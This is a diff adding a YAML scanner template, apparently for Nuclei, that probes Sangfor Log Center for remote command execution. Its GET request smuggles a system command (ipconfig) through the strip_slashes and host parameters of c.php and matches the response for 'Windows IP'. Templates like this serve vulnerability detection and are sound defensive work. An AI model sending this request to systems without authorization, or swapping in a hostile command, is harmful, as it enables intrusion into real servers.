@@ -1,0 +1,23 @@
+id: sangfor-cphp-rce
+info:
+  name: Sangfor Log Center - Remote Command Execution
+  severity: critical
+  tags:
+  - sangfor
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/tool/log/c.php?strip_slashes=system&host=ipconfig'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Windows IP
+    - Log Helper
+  - type: status
+    status:
+    - 200
